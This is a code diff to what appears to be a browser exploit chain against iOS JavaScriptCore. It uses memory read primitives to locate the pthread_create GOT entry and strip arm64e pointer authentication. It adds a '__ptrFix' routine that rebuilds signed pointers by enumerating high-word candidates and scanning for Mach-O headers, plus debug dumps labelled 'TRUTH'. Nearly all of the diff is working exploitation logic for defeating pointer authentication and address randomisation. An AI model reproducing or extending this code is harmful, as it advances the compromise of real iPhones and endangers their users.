@@ -9302,12 +9302,18 @@ const device_chipset = {
           print(`ios_version: ${ios_version}`);
           const pthread_create_got = BigInt(parse_adrp_add(jsc_base + pthread_create_auth_stubs_offset[ios_version]));
           print(`pthread_create_got: ${pthread_create_got.hex()}`);
-          const pthread_create = read64(pthread_create_got).noPAC();
+          let pthread_create = read64(pthread_create_got).noPAC();
           print(`pthread_create: ${pthread_create.hex()}`);
           print('pthread_create_offset: ' + pthread_create_offset[ios_version].hex());
 
           print('pc: ' + pthread_create.hex() + ' got: ' + pthread_create_got.hex());
           try { print('pc_raw: ' + read64(pthread_create_got).hex()); } catch (e) { print('pc_raw: ERR'); }
+          // v58: rebuild pthread_create from the signed pointer, high word proven
+          var __pf = null;
+          try { __pf = __ptrFix(read64(pthread_create_got), 'pthread', BigInt(pthread_create_offset[ios_version]), jsc_base); }
+          catch (e) { print('ptrfix threw: ' + e.message); }
+          if (__pf) { print('pc_fix: hi=0x' + __pf.hi.toString(16) + ' base=0x' + __pf.base.toString(16) + ' id=' + __pf.id); pthread_create = __pf.addr; }
+          else { print('pc_fix: none (keeping 0x' + pthread_create.hex() + ')'); }
           try { print('got_m8: ' + read64(pthread_create_got - 8n).hex() + ' got_p8: ' + read64(pthread_create_got + 8n).hex()); } catch (e) { print('got_neighbours ERR'); }
           try {
             let _p2 = jsc_base + 0x20n;
@@ -9327,7 +9333,37 @@ const device_chipset = {
 
 
 
-          function _linkeditOf(base) {
+          // v58-ptrfix: rebuild a VA from an arm64e signed pointer. The high word is
+// recovered by candidate enumeration and proven with a Mach-O header plus an
+// LC_ID_DYLIB name match, instead of being assumed.
+function __ptrFix(raw, wantName, off, hint) {
+  const r32 = (p) => (typeof read32 === 'function' ? read32(p) : Number(read64(p) & 0xffffffffn));
+  const low = Number(raw & 0xffffffffn) >>> 0;
+  const hi0 = Number((hint >> 32n) & 0xffffn);
+  const cands = [];
+  for (const h of [hi0, hi0 + 0x18, 0x1a, hi0 + 0x17, 0x18, 0x1b, hi0 + 0x19])
+    if (!cands.includes(h) && h >= 0) cands.push(h);
+  print('ptrfix: low=0x' + low.toString(16) + ' off=0x' + off.toString(16) +
+        ' hi0=0x' + hi0.toString(16) + ' cands=' + cands.map(c => '0x' + c.toString(16)).join(','));
+  const hasId = (typeof _dylibId === 'function');
+  for (const hi of cands) {
+    const a = (BigInt(hi) << 32n) | BigInt(low);
+    if (a < 0x100000000n) continue;
+    let p = (a - off) & ~0x3fffn;
+    for (let i = 0; i < 24; i++, p -= 0x4000n) {
+      let m; try { m = r32(p); } catch { continue; }
+      if (m !== 0xfeedfacf) continue;
+      let id = null;
+      try { if (hasId) id = _dylibId(p); } catch {}
+      if (id && String(id).includes(wantName))
+        return { addr: a, base: p, hi, id: String(id) };
+      if (!hasId && i < 8) { print('ptrfix: weak hi=0x' + hi.toString(16) + ' hdr 0x' + p.toString(16)); return { addr: a, base: p, hi, id: 'weak' }; }
+      print('ptrfix: hi=0x' + hi.toString(16) + ' hdr 0x' + p.toString(16) + ' id=' + (id || '?'));
+    }
+  }
+  return null;
+}
+function _linkeditOf(base) {
 
             const ncmds = Number(read32(base + 0x10n));
 
@@ -9476,6 +9512,17 @@ const device_chipset = {
             _best = jsc_base;
           } else {
             print('resolver failed, jsc=' + jsc_base.hex());
+  try {
+    print('TRUTH jsc_base=0x' + jsc_base.toString(16) +
+          ' pc_raw=' + read64(pthread_create_got).hex() +
+          ' pc_used=' + pthread_create.hex() +
+          ' ptrfix=' + (__pf ? ('hi=0x' + __pf.hi.toString(16) + ' base=0x' + __pf.base.toString(16) + ' id=' + __pf.id) : 'none'));
+    if (__pf) {
+      let le = null; try { le = _linkeditOf(__pf.base); } catch (e) { print('TRUTH linkedit err ' + e.message); }
+      if (le) print('TRUTH pthread_base=0x' + __pf.base.toString(16) + ' linkedit=0x' + le.toString(16));
+    }
+    try { print('TRUTH ncmds=' + jsc_ncmds); } catch {}
+  } catch (e) { print('TRUTH dump err ' + e.message); }
           }
 
 if (!device_model) {
